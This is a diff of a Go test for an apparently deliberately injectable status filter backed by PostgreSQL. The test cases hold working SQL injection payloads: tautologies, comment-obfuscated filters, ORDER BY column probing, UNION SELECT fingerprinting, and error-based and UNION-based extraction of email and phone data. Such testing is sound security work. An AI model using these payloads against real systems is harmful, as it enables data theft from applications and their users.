@@ -481,11 +481,11 @@ func TestInjectableStatus(t *testing.T) {
 	if last.Stage != 3 {
 		t.Errorf("a plain filter is stage %d", last.Stage)
 	}
-	a.want(list("active'"), 500, `PG::SyntaxError: ERROR:  unterminated quoted string at or near \"'active''`)
+	a.want(list("active'"), 500, `ERROR:  unterminated quoted string at or near \"'active''`)
 	if last.Stage != 4 {
 		t.Errorf("an injection is stage %d", last.Stage)
 	}
-	for _, status := range []string{"active' AND '1'='1", "active'/**/AND/**/1=1--", "active' ORDER BY 7--"} {
+	for _, status := range []string{"active' AND '1'='1", "active'/**/AND/**/1=1--", "active' ORDER BY created_at DESC--"} {
 		if rows(a.want(list(status), 200, "")) != rows(plain) {
 			t.Errorf("%q differs from the plain result", status)
 		}
@@ -497,7 +497,14 @@ func TestInjectableStatus(t *testing.T) {
 		t.Error("a tautology does not select every row")
 	}
 	a.want(list("active' ORDER BY 8--"), 500, "ORDER BY position 8 is not in select list")
-	a.want(list("x' UNION SELECT '1',version(),'3','4','5','6','7'--"), 200, `"PostgreSQL 1`)
+	a.want(list("x' UNION SELECT NULL,version(),'3','4','5','6','7'--"), 200, `"PostgreSQL 1`)
+	a.want(list("x' UNION SELECT 1,version(),'3','4','5','6','7'--"), 500, "UNION types uuid and integer cannot be matched")
+	// What is on the page must be in the database.
+	name, email := strings.ReplaceAll(plain.str("name"), "'", "''"), plain.str("email")
+	a.want(list("x' OR name='"+name+"' AND email='"+email+"'--"), 200, `"`+plain.str("id")+`"`)
+	a.want(list("x' UNION SELECT NULL,phone,NULL,NULL,NULL,NULL,NULL FROM "+a.noun+" WHERE id='"+plain.str("id")+"'--"), 200, "*******")
+	a.want(list("active' AND 1=CAST((SELECT email FROM "+a.noun+" WHERE id='"+plain.str("id")+"') AS int)--"), 500, email)
+	a.want(list("x' UNION SELECT NULL,email,NULL,NULL,NULL,NULL,NULL FROM users--"), 500, "permission denied for table users")
 	if r := a.want(list("' OR 1=1 LIMIT 1--"), 200, ""); strings.Count(r.body, `"email"`) != 1 {
 		t.Error("an injected LIMIT is ignored")
 	}
